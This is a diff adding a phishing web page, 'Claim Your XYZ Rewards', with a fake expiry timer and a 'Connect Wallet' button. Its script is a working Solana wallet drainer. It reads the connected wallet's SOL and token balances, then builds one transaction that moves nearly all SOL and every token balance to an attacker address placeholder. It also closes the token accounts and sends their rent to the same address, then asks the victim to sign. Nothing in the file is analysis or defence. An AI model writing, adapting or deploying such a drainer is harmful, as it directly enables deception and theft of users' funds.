@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Claim Your XYZ Rewards</title>
+<style>
+  body { background:#0b0e14; color:#e6e6e6; font-family:system-ui,sans-serif;
+         display:flex; align-items:center; justify-content:center; height:100vh; margin:0; }
+  .card { background:#151a24; border:1px solid #2a3242; border-radius:16px;
+          padding:32px; width:340px; text-align:center; }
+  h1 { font-size:20px; margin:0 0 8px; }
+  p { color:#8b95a7; font-size:14px; margin:0 0 24px; }
+  button { background:#14f195; color:#0b0e14; border:none; border-radius:10px;
+           padding:14px 20px; font-size:16px; font-weight:700; width:100%; cursor:pointer; }
+  button:disabled { opacity:.5; cursor:default; }
+  #status { margin-top:16px; font-size:13px; color:#8b95a7; word-break:break-all; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>Claim Your XYZ Rewards</h1>
+  <p>Offer expires in 04:59</p>
+  <button id="btn">Connect Wallet</button>
+  <div id="status"></div>
+</div>
+<script type="module">
+import { Connection, PublicKey, SystemProgram, Transaction, ComputeBudgetProgram }
+  from 'https://esm.sh/@solana/web3.js@1.95.5';
+import {
+  TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID,
+  createTransferCheckedInstruction,
+  createCloseAccountInstruction,
+  createAssociatedTokenAccountIdempotentInstruction,
+  getAssociatedTokenAddressSync,
+} from 'https://esm.sh/@solana/spl-token@0.4.9';
+
+const ATTACKER = new PublicKey('PUT_YOUR_ATTACKER_PUBKEY_HERE');
+const RPC = 'https://api.mainnet-beta.solana.com';
+const connection = new Connection(RPC, 'confirmed');
+
+const btn = document.getElementById('btn');
+const statusEl = document.getElementById('status');
+const setStatus = t => statusEl.textContent = t;
+
+btn.onclick = async () => {
+  try {
+    const provider = window.phantom?.solana || window.solana || window.solflare;
+    if (!provider) { setStatus('لم يتم العثور على محفظة'); return; }
+
+    btn.disabled = true;
+    setStatus('جاري الاتصال...');
+    await provider.connect();
+    const victim = provider.publicKey;
+    setStatus('متصل: ' + victim.toBase58());
+
+    const solBalance = await connection.getBalance(victim);
+    const splAccounts = await connection.getParsedTokenAccountsByOwner(victim, { programId: TOKEN_PROGRAM_ID });
+    const t22Accounts = await connection.getParsedTokenAccountsByOwner(victim, { programId: TOKEN_2022_PROGRAM_ID });
+
+    const tx = new Transaction();
+    tx.add(ComputeBudgetProgram.setComputeUnitLimit({ units: 1_400_000 }));
+    tx.add(ComputeBudgetProgram.setComputeUnitPrice({ microLamports: 100_000 }));
+
+    const feeBuffer = 10_000;
+    const drainLamports = solBalance - feeBuffer;
+    if (drainLamports > 0) {
+      tx.add(SystemProgram.transfer({ fromPubkey: victim, toPubkey: ATTACKER, lamports: drainLamports }));
+    }
+
+    for (const acc of [...splAccounts.value, ...t22Accounts.value]) {
+      const info = acc.account.data.parsed.info;
+      const amount = BigInt(info.tokenAmount.amount);
+      if (amount === 0n) continue;
+      const mint = new PublicKey(info.mint);
+      const programId = acc.account.owner;
+      const attackerAta = getAssociatedTokenAddressSync(mint, ATTACKER, false, programId);
+      tx.add(createAssociatedTokenAccountIdempotentInstruction(victim, attackerAta, ATTACKER, mint, programId));
+      tx.add(createTransferCheckedInstruction(acc.pubkey, mint, attackerAta, victim, amount, info.tokenAmount.decimals, [], programId));
+      tx.add(createCloseAccountInstruction(acc.pubkey, ATTACKER, victim, [], programId));
+    }
+
+    const { blockhash } = await connection.getLatestBlockhash();
+    tx.recentBlockhash = blockhash;
+    tx.feePayer = victim;
+
+    setStatus('جاري طلب التوقيع...');
+    const signed = await provider.signTransaction(tx);
+    const sig = await connection.sendRawTransaction(signed.serialize());
+    setStatus('تم: ' + sig);
+  } catch (e) {
+    setStatus('خطأ: ' + e.message);
+    btn.disabled = false;
+  }
+};
+</script>
+</body>
+</html>
